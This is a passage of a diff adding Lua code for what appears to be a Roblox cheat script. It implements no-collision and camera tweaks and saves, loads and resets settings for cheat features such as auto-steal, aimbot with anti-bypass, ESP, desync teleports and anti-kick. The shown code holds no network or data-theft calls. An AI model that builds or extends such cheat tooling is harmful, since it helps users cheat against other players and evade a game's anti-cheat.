+            NPC.parts[part] = nil
+        end)
+    end
+
+    local function unlockPart(part)
+        local e = NPC.parts[part]
+        if not e then return end
+        if e.conn then pcall(function() e.conn:Disconnect() end) end
+        if e.destroy then pcall(function() e.destroy:Disconnect() end) end
+        NPC.parts[part] = nil
+        if part and part.Parent then
+            pcall(function() part.CanCollide = e.cc end)
+            pcall(function() part.CanTouch = e.ct end)
+        end
+    end
+
+    local function reassert(char, isSelf)
+        if not char then return end
+        for _, obj in ipairs(char:GetDescendants()) do
+            if obj:IsA("BasePart") and NPC.parts[obj] then
+                if not (isSelf and obj.Name == "HumanoidRootPart") then
+                    if obj.CanCollide then pcall(function() obj.CanCollide = false end) end
+                end
+            end
+        end
+    end
+
+    local hookHumanoid
+    hookHumanoid = function(hum, char, isSelf)
+        if not NPC.charConns[char] then NPC.charConns[char] = {} end
+        table.insert(NPC.charConns[char], hum.StateChanged:Connect(function()
+            if not isOn() then return end
+            task.defer(function() if isOn() and char.Parent then reassert(char, isSelf) end end)
+        end))
+        table.insert(NPC.charConns[char], hum:GetPropertyChangedSignal("FloorMaterial"):Connect(function()
+            if not isOn() then return end
+            task.defer(function() if isOn() and char.Parent then reassert(char, isSelf) end end)
+        end))
+    end
+
+    local function hookCharacter(char, isSelf)
+        if not char then return end
+        if NPC.charConns[char] then return end
+        NPC.charConns[char] = {}
+
+        local function handle(obj)
+            if not isOn() then return end
+            if not obj:IsA("BasePart") then return end
+            if isSelf and obj.Name == "HumanoidRootPart" then return end
+            lockPart(obj, not isSelf)
+        end
+
+        for _, obj in ipairs(char:GetDescendants()) do handle(obj) end
+        table.insert(NPC.charConns[char], char.DescendantAdded:Connect(handle))
+
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if not hum then
+            local hc
+            hc = char.ChildAdded:Connect(function(c)
+                if c:IsA("Humanoid") then
+                    hc:Disconnect()
+                    hookHumanoid(c, char, isSelf)
+                end
+            end)
+            table.insert(NPC.charConns[char], hc)
+        else
+            hookHumanoid(hum, char, isSelf)
+        end
+        table.insert(NPC.charConns[char], char.AncestryChanged:Connect(function(_, parent)
+            if parent == nil then
+                for _, c in ipairs(NPC.charConns[char] or {}) do pcall(function() c:Disconnect() end) end
+                NPC.charConns[char] = nil
+            end
+        end))
+    end
+
+    local function ownedByOtherPlayer(part)
+        local root = part.AssemblyRootPart
+        if not root then return false end
+        local model = root:FindFirstAncestorOfClass("Model")
+        if not model then return false end
+        local plr = Players:GetPlayerFromCharacter(model)
+        return plr ~= nil and plr ~= LP
+    end
+
+    local function hookWorkspacePart(obj)
+        if not isOn() then return end
+        if not obj:IsA("BasePart") then return end
+        if NPC.parts[obj] then return end
+        task.defer(function()
+            if not isOn() then return end
+            if not obj.Parent then return end
+            if ownedByOtherPlayer(obj) then lockPart(obj, true) end
+        end)
+    end
+
+    local function startCore()
+        if NPC.running then return end
+        NPC.running = true
+
+        for _, c in ipairs(NPC.connections or {}) do pcall(function() c:Disconnect() end) end
+        NPC.connections = {}
+        local function track(c) table.insert(NPC.connections, c) end
+
+        local function watchPlayer(plr)
+            if plr == LP then return end
+            if plr.Character then hookCharacter(plr.Character, false) end
+            track(plr.CharacterAdded:Connect(function(char)
+                if isOn() then hookCharacter(char, false) end
+            end))
+        end
+        for _, plr in ipairs(Players:GetPlayers()) do watchPlayer(plr) end
+        track(Players.PlayerAdded:Connect(watchPlayer))
+
+        if LP.Character then hookCharacter(LP.Character, true) end
+        track(LP.CharacterAdded:Connect(function(char)
+            if isOn() then hookCharacter(char, true) end
+        end))
+
+        for _, obj in ipairs(Workspace:GetChildren()) do hookWorkspacePart(obj) end
+        track(Workspace.DescendantAdded:Connect(hookWorkspacePart))
+
+        if SELF_VERIFY_INTERVAL > 0 then
+            local acc = 0
+            track(RunService.Heartbeat:Connect(function(dt)
+                if not isOn() then return end
+                acc = acc + (dt or 0)
+                if acc < SELF_VERIFY_INTERVAL then return end
+                acc = 0
+                for _, plr in ipairs(Players:GetPlayers()) do
+                    local char = plr.Character
+                    if char then
+                        local isSelf = (plr == LP)
+                        reassert(char, isSelf)
+                        for _, obj in ipairs(char:GetDescendants()) do
+                            if obj:IsA("BasePart") and not NPC.parts[obj] then
+                                if not (isSelf and obj.Name == "HumanoidRootPart") then
+                                    lockPart(obj, not isSelf)
+                                end
+                            end
+                        end
+                    end
+                end
+            end))
+        end
+    end
+
+    local function stopCore()
+        if not NPC.running then return end
+        NPC.running = false
+
+        for _, c in ipairs(NPC.connections or {}) do pcall(function() c:Disconnect() end) end
+        NPC.connections = {}
+
+        for char, conns in pairs(NPC.charConns) do
+            for _, c in ipairs(conns) do pcall(function() c:Disconnect() end) end
+            NPC.charConns[char] = nil
+        end
+
+        for part in pairs(NPC.parts) do unlockPart(part) end
+        NPC.parts = {}
+    end
+
+    function _G.SetNoPlayerCollision(on)
+        on = on and true or false
+        noPlayerCollisionEnabled = on
+        if on then startCore() else stopCore() end
+    end
+end
+
+function setNoPlayerCollision(on)
+    on = on and true or false
+    noPlayerCollisionEnabled = on
+    if on then
+        if _G.SetNoPlayerCollision then _G.SetNoPlayerCollision(true) end
+    else
+        if _G.SetNoPlayerCollision then _G.SetNoPlayerCollision(false) end
+    end
+end
+
+-- ═══════════════════════════════════════════════════════════════════════════
+-- NO CAMERA COLLISION
+-- ═══════════════════════════════════════════════════════════════════════════
+_G._NoCamCollision = _G._NoCamCollision or {
+    targetZoom = 10,
+    currentZoom = 10,
+    zoomConn = nil,
+    watchConns = {},
+    resync = true,
+}
+
+function enableNoCamCollision()
+    noCamCollisionEnabled = true
+    local NC = _G._NoCamCollision
+    local cam0 = workspace.CurrentCamera
+    NC.targetZoom  = math.clamp(10, LP.CameraMinZoomDistance, LP.CameraMaxZoomDistance)
+    NC.currentZoom = NC.targetZoom
+    NC.resync = true
+
+    if NC.zoomConn then NC.zoomConn:Disconnect() end
+    NC.zoomConn = UIS.InputChanged:Connect(function(input, gameProcessed)
+        if not noCamCollisionEnabled then return end
+        if gameProcessed then return end
+        if input.UserInputType == Enum.UserInputType.MouseWheel then
+            local curMin = LP.CameraMinZoomDistance
+            local curMax = LP.CameraMaxZoomDistance
+            NC.targetZoom = math.clamp(NC.targetZoom - (input.Position.Z * 4), curMin, curMax)
+        end
+    end)
+
+    for _, c in ipairs(NC.watchConns or {}) do pcall(function() c:Disconnect() end) end
+    NC.watchConns = {}
+    local function askResync() NC.resync = true end
+    table.insert(NC.watchConns, LP:GetPropertyChangedSignal("CameraMinZoomDistance"):Connect(askResync))
+    table.insert(NC.watchConns, LP:GetPropertyChangedSignal("CameraMaxZoomDistance"):Connect(askResync))
+    table.insert(NC.watchConns, workspace:GetPropertyChangedSignal("CurrentCamera"):Connect(askResync))
+    table.insert(NC.watchConns, LP.CharacterAdded:Connect(askResync))
+    if cam0 then
+        table.insert(NC.watchConns, cam0:GetPropertyChangedSignal("CameraType"):Connect(askResync))
+        table.insert(NC.watchConns, cam0:GetPropertyChangedSignal("CameraSubject"):Connect(askResync))
+    end
+
+    pcall(function() RunService:UnbindFromRenderStep("FictionNoCamCollision") end)
+    RunService:BindToRenderStep("FictionNoCamCollision", Enum.RenderPriority.Camera.Value + 1, function(deltaTime)
+        if not noCamCollisionEnabled then return end
+        local cam = workspace.CurrentCamera
+        if not cam then return end
+        if cam.CameraType == Enum.CameraType.Scriptable then NC.resync = true return end
+        if cam.CameraSubject == nil then NC.resync = true return end
+
+        local char = LP.Character
+        local hrp = char and char:FindFirstChild("HumanoidRootPart")
+        if not hrp then NC.resync = true return end
+
+        local curMin = LP.CameraMinZoomDistance
+        local curMax = LP.CameraMaxZoomDistance
+        if curMax <= 1 then NC.resync = true return end
+
+        local realZoom = (cam.CFrame.Position - cam.Focus.Position).Magnitude
+        if realZoom < 0.6 then NC.resync = true return end
+
+        if NC.resync or realZoom > NC.currentZoom + 0.5 then
+            NC.targetZoom  = math.clamp(realZoom, curMin, curMax)
+            NC.currentZoom = NC.targetZoom
+            NC.resync = false
+        end
+
+        NC.targetZoom  = math.clamp(NC.targetZoom, curMin, curMax)
+        NC.currentZoom = NC.currentZoom + (NC.targetZoom - NC.currentZoom) * math.min(deltaTime * 15, 1)
+        cam.CFrame = cam.Focus * cam.CFrame.Rotation * _CFnew(0, 0, NC.currentZoom)
+    end)
+end
+
+function disableNoCamCollision()
+    noCamCollisionEnabled = false
+    pcall(function() RunService:UnbindFromRenderStep("FictionNoCamCollision") end)
+    if _G._NoCamCollision.zoomConn then _G._NoCamCollision.zoomConn:Disconnect(); _G._NoCamCollision.zoomConn = nil end
+    for _, c in ipairs(_G._NoCamCollision.watchConns or {}) do pcall(function() c:Disconnect() end) end
+    _G._NoCamCollision.watchConns = {}
+end
+
+-- ═══════════════════════════════════════════════════════════════════════════
+-- CONFIG
+-- ═══════════════════════════════════════════════════════════════════════════
+function buildConfigTable()
+    local config = {
+        normalSpeed = NS,
+        carrySpeed = CS,
+        laggerSpeed1 = LAGGER_SPEED,
+        laggerSpeed2 = LAGGER_CARRY_SPEED,
+        stealRadius = CONFIG.STEAL_RANGE,
+        antiRagdollMode = antiRagdollMode,
+        antiDieEnabled = antiDieEnabled,
+        autoSteal = CONFIG.AUTO_STEAL_ENABLED,
+        medusaCounter = medusaCounterEnabled,
+        batCounter = batCounterEnabled,
+        batCounterV2 = batCounterV2Enabled,
+        laggerToggled = laggerToggled,
+        laggerCarryToggled = laggerCarryToggled,
+        carryMode = speedMode,
+        batAimbotSpeed = BAT_AIMBOT_SPEED,
+        dropMode = dropMode,
+        stretchEnabled = stretchEnabled,
+        stretchFOV = stretchFOV,
+        fovEnabled = fovEnabled,
+        fovValue = fovValue,
+        uiScale = uiScaleValue,
+        animPack = currentAnimPack,
+        espEnabled = espEnabled,
+        antiLag = antiLagEnabled,
+        tpBatEnabled = batDesyncTpEnabled,
+        neonWeather = neonWeatherEnabled,
+        skyTheme = skyTheme,
+        autoBatV2Enabled = autoBatV2Enabled,
+        selectedAimbotMode              = selectedAimbotMode,
+        ANTI_BYPASS_AIMBOT_SPEED        = _G.AceAntiBypassAimbotSpeed,
+        ANTI_BYPASS_LAGGER_AIMBOT_SPEED = _G.AceAntiBypassLaggerAimbotSpeed,
+        antiBypassAimbotEnabled         = _G.AceAntiBypassAimbotOn == true,
+        katanaSkinEnabled = katanaSkinEnabled,
+        minecraftBatSkinEnabled = minecraftBatSkinEnabled,
+        minecraftBatSkinColorMode = minecraftBatSkinColorMode,
+        cleanHubSongIndex = CleanHubSongIndex,
+        cleanHubAutoTPDown = CleanHubAutoTPDown,
+        cleanHubAutoTPDownHeight = CleanHubAutoTPDownHeight,
+        cleanHubShowE01Warning = CleanHubShowE01Warning,
+        unwalk = unwalkEnabled,
+        holdJumpEnabled = infJumpEnabled,
+        holdJumpMode    = infJumpMode,
+        mirrorTPDown    = mirrorTPDownEnabled,
+        safeMode        = antiKickEnabled,
+        noPlayerCollision = noPlayerCollisionEnabled == true,
+        noCamCollision    = noCamCollisionEnabled == true,
+        hideMobileButtons = _G.AmbitiousHideMobileButtons == true,
+        mobileHideList  = _G.AmbitiousMobileHideList,
+        mobileButtonPositions = savedButtonPositions,
+        dropBrainrotKey = {kb = KB.DropBrainrot.kb and KB.DropBrainrot.kb.Name, gp = KB.DropBrainrot.gp and KB.DropBrainrot.gp.Name},
+        autoLeftKey = {kb = KB.AutoLeft.kb and KB.AutoLeft.kb.Name, gp = KB.AutoLeft.gp and KB.AutoLeft.gp.Name},
+        autoRightKey = {kb = KB.AutoRight.kb and KB.AutoRight.kb.Name, gp = KB.AutoRight.gp and KB.AutoRight.gp.Name},
+        autoBatKey = {kb = KB.AutoBat.kb and KB.AutoBat.kb.Name, gp = KB.AutoBat.gp and KB.AutoBat.gp.Name},
+        tpFloorKey = {kb = KB.TPFloor.kb and KB.TPFloor.kb.Name, gp = KB.TPFloor.gp and KB.TPFloor.gp.Name},
+        carryToggleKey = {kb = KB.CarryToggle.kb and KB.CarryToggle.kb.Name, gp = KB.CarryToggle.gp and KB.CarryToggle.gp.Name},
+        laggerModeKey = {kb = KB.LaggerMode.kb and KB.LaggerMode.kb.Name, gp = KB.LaggerMode.gp and KB.LaggerMode.gp.Name},
+        tpBatKey = {kb = KB.TPBat.kb and KB.TPBat.kb.Name, gp = KB.TPBat.gp and KB.TPBat.gp.Name},
+        batV2Key = {kb = KB.BatV2.kb and KB.BatV2.kb.Name, gp = KB.BatV2.gp and KB.BatV2.gp.Name},
+        instaResetKey = {kb = KB.InstaReset.kb and KB.InstaReset.kb.Name, gp = KB.InstaReset.gp and KB.InstaReset.gp.Name},
+        tpBatFloatingPos = tpBatFloatingPos,
+        batV2FloatingPos = batV2FloatingPos,
+        instaResetFloatingPos = instaResetFloatingPos,
+        bodyLockEnabled = bodyLockEnabled,
+        bodyLockRange = bodyLockRange,
+        progressBarPos = savedProgressBarPos,
+        progressBarScale = progressBarScale,
+        lockUI = uiLocked,
+        editMode = editModeEnabled,
+        floatingButtonScale = floatingButtonScale,
+        outfitIndex = currentOutfitIndex,
+        backgroundIndex = backgroundIndex,
+        backgroundImageTransparency = backgroundImageTransparency,
+        themeColor = currentColorTheme,
+        useCarrySystem = useCarrySystem,
+        autoStealVariant = autoStealVariant,
+        carrySysNormal = CarrySystem.normalSpeed,
+        carrySysCarry = CarrySystem.carrySpeed,
+        carrySysLagger = CarrySystem.laggerSpeed,
+        carrySysLaggerCarry = CarrySystem.laggerCarrySpeed,
+        carrySysSoftStealSpeed = CarrySystem.softStealSpeed,
+        carrySysSoftStealRadius = CarrySystem.softStealRadius,
+    }
+    if pbFrame then
+        config.progressBarPos = {
+            XScale = pbFrame.Position.X.Scale,
+            XOffset = pbFrame.Position.X.Offset,
+            YScale = pbFrame.Position.Y.Scale,
+            YOffset = pbFrame.Position.Y.Offset
+        }
+    end
+    if MobilePanel and MobilePanel:FindFirstChild("FloatingPanel") then
+        local container = MobilePanel:FindFirstChild("FloatingPanel")
+        config.mobilePanelPos = {
+            XScale = container.Position.X.Scale,
+            XOffset = container.Position.X.Offset,
+            YScale = container.Position.Y.Scale,
+            YOffset = container.Position.Y.Offset
+        }
+    end
+    return config
+end
+
+function saveAllSettings()
+    if _isResetting then return true end
+    local config = buildConfigTable()
+    local json = HS:JSONEncode(config)
+    if json == _lastSavedJSON then return true end
+    local success, err = pcall(function() writefile(CONFIG_FILE, json) end)
+    if success then _lastSavedJSON = json end
+    return success
+end
+
+function loadAllSettings()
+    if not isfile or not isfile(CONFIG_FILE) then return false end
+    local success, data = pcall(function() return HS:JSONDecode(readfile(CONFIG_FILE)) end)
+    if not success or not data then return false end
+    _isLoading = true
+    NS = data.normalSpeed or NS
+    CS = data.carrySpeed or CS
+    LAGGER_SPEED = data.laggerSpeed1 or LAGGER_SPEED
+    LAGGER_CARRY_SPEED = data.laggerSpeed2 or LAGGER_CARRY_SPEED
+    CONFIG.STEAL_RANGE = data.stealRadius or CONFIG.STEAL_RANGE
+    if radInput then radInput.Text = tostring(CONFIG.STEAL_RANGE) end
+    uiLocked = data.lockUI or true
+    editModeEnabled = data.editMode or false
+    if data.antiRagdollMode then
+        antiRagdollMode = data.antiRagdollMode
+    else
+        antiRagdollMode = data.antiRagdoll and "v2" or "off"
+    end
+    antiDieEnabled = data.antiDieEnabled or false
+    antiFlingEnabled = data.antiFlingEnabled or false
+    CONFIG.AUTO_STEAL_ENABLED = data.autoSteal or false
+    medusaCounterEnabled = data.medusaCounter or false
+    batCounterEnabled = data.batCounter or false
+    batCounterV2Enabled = data.batCounterV2 or false
+    unwalkEnabled = data.unwalk or false
+    antiLagEnabled = data.antiLag or false
+    laggerToggled = data.laggerToggled or false
+    speedMode = data.carryMode or false
+    laggerCarryToggled = data.laggerCarryToggled or false
+
+    uiScaleValue = data.uiScale or 78
+    if mainUIScale then mainUIScale.Scale = uiScaleValue / 100 end
+    progressBarScale = data.progressBarScale or 1
+    if pbScale then pbScale.Scale = progressBarScale end
+    espEnabled = data.espEnabled or false
+    if espEnabled then toggleESP(true) else toggleESP(false) end
+    currentColorTheme = "Gris"
+    selectedColor = COLOR_THEMES["Gris"]
+
+    _G.AceAntiBypassLoadFromConfig(data)
+    autoBatV2Enabled = _G.AceAntiBypassAimbotOn == true
+    if autoBatV2Enabled then
+        task.defer(function()
+            enableBatV2()
+            if autoBatV2SetVisual then autoBatV2SetVisual(true) end
+        end)
+    else
+        if autoBatV2SetVisual then autoBatV2SetVisual(false) end
+    end
+
+    katanaSkinEnabled = data.katanaSkinEnabled or false
+    minecraftBatSkinEnabled = data.minecraftBatSkinEnabled or false
+    minecraftBatSkinColorMode = data.minecraftBatSkinColorMode or "Default"
+    if MinecraftBatSetVisual then MinecraftBatSetVisual(minecraftBatSkinEnabled) end
+    if MinecraftBatColorSelector then MinecraftBatColorSelector.Text = minecraftBatSkinColorMode end
+    if minecraftBatSkinEnabled then
+        MinecraftBatSkin.State.enabled = true
+        MinecraftBatSkin.SetColorMode(minecraftBatSkinColorMode)
+        task.defer(function() pcall(MinecraftBatSkin.Apply) end)
+    else
+        MinecraftBatSkin.State.enabled = false
+        task.defer(function() pcall(MinecraftBatSkin.Remove) end)
+    end
+    if type(data.cleanHubSongIndex)=="number" then CleanHubSongIndex=math.clamp(math.floor(data.cleanHubSongIndex),1,#CleanHubSongs) end
+    CleanHubAutoTPDown = data.cleanHubAutoTPDown == true
+    CleanHubAutoTPDownHeight = math.clamp(tonumber(data.cleanHubAutoTPDownHeight) or CleanHubAutoTPDownHeight, 0, 500)
+    CleanHubShowE01Warning = data.cleanHubShowE01Warning == true
+    if CleanHubAutoTPDownSetVisual then CleanHubAutoTPDownSetVisual(CleanHubAutoTPDown) end
+    if CleanHubShowE01WarningSetVisual then CleanHubShowE01WarningSetVisual(CleanHubShowE01Warning) end
+    if katanaSkinEnabled then
+        task.defer(function() pcall(function() KatanaSkin.ApplySkin("KATANA") end) end)
+    end
+    tpBatVersion = 1
+    _G.__tpBatV2Distance = 8
+
+    infJumpEnabled      = data.holdJumpEnabled == true
+    infJumpMode         = (data.holdJumpMode == "MANUAL") and "MANUAL" or "HOLD"
+    mirrorTPDownEnabled = data.mirrorTPDown == true
+    antiKickEnabled     = data.safeMode == true
+
+    noPlayerCollisionEnabled = data.noPlayerCollision == true
+    noCamCollisionEnabled    = data.noCamCollision == true
+    if noPlayerCollisionEnabled then
+        if _G.SetNoPlayerCollision then _G.SetNoPlayerCollision(true) end
+    end
+    if noCamCollisionEnabled then
+        enableNoCamCollision()
+    end
+    if setNoPlayerCollisionVisual then
+        setNoPlayerCollisionVisual(noPlayerCollisionEnabled)
+    end
+    if setNoCamCollisionVisual then
+        setNoCamCollisionVisual(noCamCollisionEnabled)
+    end
+
+    _G.AmbitiousHideMobileButtons = data.hideMobileButtons == true
+    _G.AmbitiousMobileHideList    = (type(data.mobileHideList) == "table") and data.mobileHideList or {}
+
+    local tpBatStateLoaded = data.tpBatEnabled or false
+    if tpBatStateLoaded then
+        task.defer(function()
+            startBatDesyncTp()
+            if batDesyncTpSetVisual then batDesyncTpSetVisual(true) end
+        end)
+    else
+        if batDesyncTpSetVisual then batDesyncTpSetVisual(false) end
+    end
+    skyTheme = data.skyTheme or "Off"
+    if skyTheme ~= "Off" then pcall(applyCustomSky, skyTheme) end
+    if skySelectorLabel then skySelectorLabel.Text = skyTheme end
+    neonWeatherEnabled = data.neonWeather or false
+    if neonWeatherEnabled then
+        task.defer(function() toggleNeonWeather(true) end)
+    else
+        toggleNeonWeather(false)
+        skyTheme = "Off"
+        pcall(applyCustomSky, "Off")
+        if skySelectorLabel then skySelectorLabel.Text = "Off" end
+    end
+    if data.animPack and ANIM_PACKS[data.animPack] then
+        startAnimPack(data.animPack)
+    else
+        currentAnimPack = "Off"
+        stopAnimPack()
+    end
+    local function lk(e, d)
+        if not d then return end
+        if d.kb and Enum.KeyCode[d.kb] then e.kb = Enum.KeyCode[d.kb] end
+        if d.gp and Enum.KeyCode[d.gp] then e.gp = Enum.KeyCode[d.gp] end
+    end
+    lk(KB.DropBrainrot, data.dropBrainrotKey)
+    lk(KB.AutoLeft, data.autoLeftKey)
+    lk(KB.AutoRight, data.autoRightKey)
+    lk(KB.AutoBat, data.autoBatKey)
+    lk(KB.TPFloor, data.tpFloorKey)
+    lk(KB.CarryToggle, data.carryToggleKey)
+    lk(KB.LaggerMode, data.laggerModeKey)
+    lk(KB.TPBat, data.tpBatKey)
+    lk(KB.BatV2, data.batV2Key)
+    lk(KB.InstaReset, data.instaResetKey)
+    if data.mobileButtonPositions then savedButtonPositions = data.mobileButtonPositions end
+    if data.mobilePanelPos then savedMobilePanelPos = data.mobilePanelPos end
+    if data.tpBatFloatingPos then tpBatFloatingPos = data.tpBatFloatingPos end
+    if data.batV2FloatingPos then batV2FloatingPos = data.batV2FloatingPos end
+    if data.instaResetFloatingPos then instaResetFloatingPos = data.instaResetFloatingPos end
+    if data.progressBarPos then savedProgressBarPos = data.progressBarPos end
+    if data.bodyLockEnabled ~= nil then
+        bodyLockEnabled = data.bodyLockEnabled
+        if bodyLockEnabled then
+            task.defer(function()
+                if bodyLockSetVisual then bodyLockSetVisual(true) end
+                startBodyLock()
+            end)
+        end
+    end
+    if data.bodyLockRange then
+        bodyLockRange = data.bodyLockRange
+        if bodyLockRangeBox then bodyLockRangeBox.Text = tostring(bodyLockRange) end
+    end
+    dropMode = data.dropMode or 1
+    stretchEnabled = data.stretchEnabled or false
+    fovValue = data.fovValue or 70
+    fovEnabled = data.fovEnabled or false
+    if fovSliderSet then fovSliderSet(fovValue) end
+    if fovEnabled then enableCustomFov() end
+    if setFovVisual then setFovVisual(fovEnabled) end
+    stretchFOV = data.stretchFOV or 120
+    BAT_AIMBOT_SPEED = data.batAimbotSpeed or BAT_AIMBOT_SPEED
+    floatingButtonScale = data.floatingButtonScale or 1
+    if data.outfitIndex and data.outfitIndex >= 1 and data.outfitIndex <= #OUTFITS then
+        currentOutfitIndex = data.outfitIndex
+        task.defer(function()
+            pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
+            if outfitSelectorLabel then
+                outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
+            end
+        end)
+    end
+
+    if data.backgroundIndex then
+        backgroundIndex = _clamp(data.backgroundIndex, 1, #BACKGROUND_IMAGES)
+    end
+    if data.backgroundImageTransparency ~= nil then
+        backgroundImageTransparency = _clamp(data.backgroundImageTransparency, 0, 1)
+    end
+
+    useCarrySystem = data.useCarrySystem or false
+    autoStealVariant = _clamp(tonumber(data.autoStealVariant) or 1, 1, 3)
+    if autoStealVariantLabel then
+        autoStealVariantLabel.Text = autoStealVariantName(autoStealVariant)
+    end
+    CarrySystem.normalSpeed = data.carrySysNormal or NS
+    CarrySystem.carrySpeed = data.carrySysCarry or CS
+    CarrySystem.laggerSpeed = data.carrySysLagger or LAGGER_SPEED
+    CarrySystem.laggerCarrySpeed = data.carrySysLaggerCarry or LAGGER_CARRY_SPEED
+    CarrySystem.softStealSpeed = data.carrySysSoftStealSpeed or 30
+    CarrySystem.softStealRadius = data.carrySysSoftStealRadius or 10
+    if useCarrySystem then
+        CarrySystem:start()
+        CarrySystem.speedToggled = speedMode
+        if laggerCarryToggled then
+            CarrySystem:setLaggerMode(2)
+        elseif laggerToggled then
+            CarrySystem:setLaggerMode(1)
+        else
+            CarrySystem:setLaggerMode(0)
+        end
+    else
+        CarrySystem:stop()
+    end
+
+    autoBatEnabled = false
+    autoLeftEnabled = false
+    autoRightEnabled = false
+    if dropModeBtnRef then dropModeBtnRef.Text = dropMode == 1 and "Fling" or "Jump Drop" end
+    refreshSpeedModeLabel()
+
+    if unwalkEnabled then
+        task.defer(function()
+            startUnwalk()
+            if setUnwalkVisual then setUnwalkVisual(true) end
+        end)
+    else
+        if setUnwalkVisual then setUnwalkVisual(false) end
+    end
+
+    _lastSavedJSON = HS:JSONEncode(buildConfigTable())
+    _isLoading = false
+    return true
+end
+
+function forceResetUI()
+    if normalBox then normalBox.Text = tostring(NS) end
+    if carryBox then carryBox.Text = tostring(CS) end
+    if radInput then radInput.Text = tostring(CONFIG.STEAL_RANGE) end
+    if laggerBox then laggerBox.Text = tostring(LAGGER_SPEED) end
+    if lagger2Box then lagger2Box.Text = tostring(LAGGER_CARRY_SPEED) end
+    if batSpeedBox then batSpeedBox.Text = tostring(BAT_AIMBOT_SPEED) end
+    if uiScaleBox then uiScaleBox.Text = tostring(uiScaleValue) end
+    if dropModeBtnRef then dropModeBtnRef.Text = dropMode == 1 and "Fling" or "Jump Drop" end
+    if bodyLockRangeBox then bodyLockRangeBox.Text = tostring(bodyLockRange) end
+    if carrySysNormalBox then carrySysNormalBox.Text = tostring(CarrySystem.normalSpeed) end
+    if carrySysCarryBox then carrySysCarryBox.Text = tostring(CarrySystem.carrySpeed) end
+    if carrySysLaggerBox then carrySysLaggerBox.Text = tostring(CarrySystem.laggerSpeed) end
+    if carrySysLaggerCarryBox then carrySysLaggerCarryBox.Text = tostring(CarrySystem.laggerCarrySpeed) end
+    if carrySysSoftStealSpeedBox then carrySysSoftStealSpeedBox.Text = tostring(CarrySystem.softStealSpeed) end
+    if carrySysSoftStealRadiusBox then carrySysSoftStealRadiusBox.Text = tostring(CarrySystem.softStealRadius) end
+    if carrySystemToggleSetter then carrySystemToggleSetter(useCarrySystem) end
+    local function safeSet(fn, val) if fn then fn(val) end end
+    safeSet(autoBatSetVisual, false)
+    safeSet(autoLeftSetVisual, false)
+    safeSet(autoRightSetVisual, false)
+    safeSet(setBatCounterVisual, false)
+    safeSet(setBatCounterV2Visual, false)
+    safeSet(setMedusaVisual, false)
+    safeSet(setUnwalkVisual, false)
+    safeSet(setAntiLagVisual, false)
+    safeSet(setLockUIVisual, false)
+    safeSet(setEditModeVisual, false)
+    safeSet(setInstaGrab, false)
+    safeSet(batDesyncTpSetVisual, false)
+    safeSet(setESPVIsual, false)
+    safeSet(bodyLockSetVisual, false)
+    safeSet(setNeonWeatherVisual, false)
+    safeSet(autoBatV2SetVisual, false)
+    safeSet(setAntiDieVisual, false)
+    safeSet(MinecraftBatSetVisual, false)
+    safeSet(setSafeModeVisual, false)
+    safeSet(mirrorTPDownSetVisual, false)
+    safeSet(infJumpSetVisual, false)
+    safeSet(infJumpModeSetVisual, nil)
+    noPlayerCollisionEnabled = false
+    noCamCollisionEnabled = false
+    if _G.SetNoPlayerCollision then _G.SetNoPlayerCollision(false) end
+    disableNoCamCollision()
+    safeSet(setNoPlayerCollisionVisual, false)
+    safeSet(setNoCamCollisionVisual, false)
+    if _G.stretchToggleSetter then _G.stretchToggleSetter(false) end
+    safeSet(mobSetAutoBat, false)
+    safeSet(mobSetAutoLeft, false)
+    safeSet(mobSetAutoRight, false)
+    safeSet(mobSetDropBR, false)
+    safeSet(mobSetTpDown, false)
+    safeSet(mobSetCarry, false)
+    safeSet(mobSetLagger1, false)
+    safeSet(mobSetLagger2, false)
+    autoStealVariant = 1
+    if autoStealVariantLabel then autoStealVariantLabel.Text = autoStealVariantName(1) end
+    tpBatVersion = 1
+    _G.__tpBatV2Distance = 8
+    minecraftBatSkinEnabled = false
+    minecraftBatSkinColorMode = "Default"
+    MinecraftBatSkin.State.enabled = false
+    MinecraftBatSkin.State.colorMode = "Default"
+    pcall(MinecraftBatSkin.Remove)
+    if MinecraftBatColorSelector then MinecraftBatColorSelector.Text = "Default" end
+    refreshSpeedModeLabel()
+    updateProgressBarVisibility()
+    disableAntiLag()
+    toggleNeonWeather(false)
+    skyTheme = "Off"
+    pcall(applyCustomSky, "Off")
+    if skySelectorLabel then skySelectorLabel.Text = "Off" end
+    disableBatV2()
+    if antiDieEnabled then
+        AntiDieModule.stop()
+        antiDieEnabled = false
+    end
+    if antiFlingEnabled then
+        AntiFlingShieldModule.stop()
+        antiFlingEnabled = false
+    end
+    for _, ref in ipairs(keyButtonRefs) do
+        local entry = ref.entry
+        local label = (entry.gp and entry.gp.Name) or (entry.kb and entry.kb.Name) or "None"
+        ref.btn.Text = label
+    end
+    currentColorTheme = "Gris"
+    selectedColor = COLOR_THEMES["Gris"]
+    updateAllUIThemeColors(selectedColor)
+    backgroundIndex = 1
+    if backgroundImage then
+        applyBackground(1)
+    end
+    if contentPages and contentPages["Visual"] then
+        local vPage = contentPages["Visual"]
+        for _, child in ipairs(vPage:GetChildren()) do
+            if child:IsA("Frame") and child:FindFirstChild("BackgroundPreview") then
+                local previewImage = child.BackgroundPreview:FindFirstChild("PreviewImage")
+                local previewPlaceholder = child.BackgroundPreview:FindFirstChild("PreviewPlaceholder")
+                if previewImage then previewImage.Image = "" end
+                if previewPlaceholder then previewPlaceholder.Visible = true end
+                break
+            end
+        end
+    end
+    if miniBtn then miniBtn.TextColor3 = Color3.fromRGB(210, 210, 220) end
+    local pGui = LP:FindFirstChild("PlayerGui")
+    if pGui then
+        local bb = pGui:FindFirstChild("RagCountdownBillboard")
+        if bb then
+            local lbl = bb:FindFirstChildOfClass("TextLabel")
+            if lbl then lbl.TextColor3 = Color3.fromRGB(255, 255, 255) end
+        end
+    end
+    if MobilePanel then
+        local container = MobilePanel:FindFirstChild("FloatingPanel")
+        if container then
+            local btnContainer = container:FindFirstChild("ButtonsContainer")
+            if btnContainer then
+                for _, btn in ipairs(btnContainer:GetChildren()) do
+                    if btn:IsA("TextButton") then
+                        local label = btn:FindFirstChildOfClass("TextLabel")
+                        if label then
+                            local isActive = btn.BackgroundColor3 == selectedColor
+                            if not isActive then label.TextColor3 = selectedColor end
+                        end
+                    end
+                end
+            end
+        end
+    end
+    saveAllSettings()
+end
+
+function resetFloatingPositions()
+    if MobilePanel and MobilePanel:FindFirstChild("FloatingPanel") then
+        local container = MobilePanel:FindFirstChild("FloatingPanel")
